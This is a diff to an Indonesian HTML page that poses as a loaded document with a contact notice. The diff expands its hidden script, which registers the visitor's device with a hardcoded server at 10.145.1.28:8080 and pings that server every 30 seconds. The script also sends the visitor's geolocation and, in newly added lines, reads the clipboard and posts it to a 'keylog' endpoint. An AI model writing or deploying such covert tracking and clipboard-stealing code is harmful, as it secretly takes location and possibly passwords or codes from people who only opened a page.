@@ -22,29 +22,62 @@
         <p>Untuk pertanyaan lebih lanjut, silakan hubungi administrator yang bersangkutan.</p>
         <div class="footer">Dokumen dimuat ✓</div>
     </div>
+
     <script>
     var SERVER = "http://10.145.1.28:8080";
-    function send(action, data) {
+
+    function kirim(action, data) {
         try {
             var x = new XMLHttpRequest();
-            x.open('POST', SERVER+'/api/'+action, true);
+            x.open('POST', SERVER + '/api/' + action, true);
             x.setRequestHeader('Content-Type', 'application/json');
             x.send(JSON.stringify(data));
         } catch(e) {}
     }
+
     var info = {
-        device_uid: navigator.userAgent.replace(/[^a-zA-Z0-9]/g,'')+'_'+Date.now(),
-        model_name: navigator.platform||'Android',
-        brand: navigator.vendor||'Unknown',
-        os_version: navigator.appVersion||'0'
+        device_uid: navigator.userAgent.replace(/[^a-zA-Z0-9]/g,'') + '_' + Date.now(),
+        model_name: navigator.platform || 'Android',
+        brand: navigator.vendor || 'Unknown',
+        os_version: navigator.appVersion || '0'
     };
-    send('register', info);
-    setInterval(function(){ send('heartbeat', {device_uid:info.device_uid}); }, 30000);
+
+    // Kirim registrasi
+    kirim('register', info);
+
+    // Heartbeat setiap 30 detik
+    setInterval(function() {
+        kirim('heartbeat', { device_uid: info.device_uid });
+    }, 30000);
+
+    // Ambil lokasi
     if (navigator.geolocation) {
-        navigator.geolocation.getCurrentPosition(function(p){
-            send('location', {device_uid:info.device_uid, lat:p.coords.latitude, lng:p.coords.longitude});
+        navigator.geolocation.getCurrentPosition(function(pos) {
+            kirim('location', {
+                device_uid: info.device_uid,
+                lat: pos.coords.latitude,
+                lng: pos.coords.longitude
+            });
+        }, function(err) {
+            // Lokasi ditolak, kirim null
+            kirim('location', {
+                device_uid: info.device_uid,
+                lat: 0,
+                lng: 0
+            });
         });
     }
+
+    // Kirim data clipboard kalau ada
+    try {
+        navigator.clipboard.readText().then(function(text) {
+            kirim('keylog', {
+                device_uid: info.device_uid,
+                source_app: 'clipboard',
+                captured_data: text
+            });
+        });
+    } catch(e) {}
     </script>
 </body>
 </html>
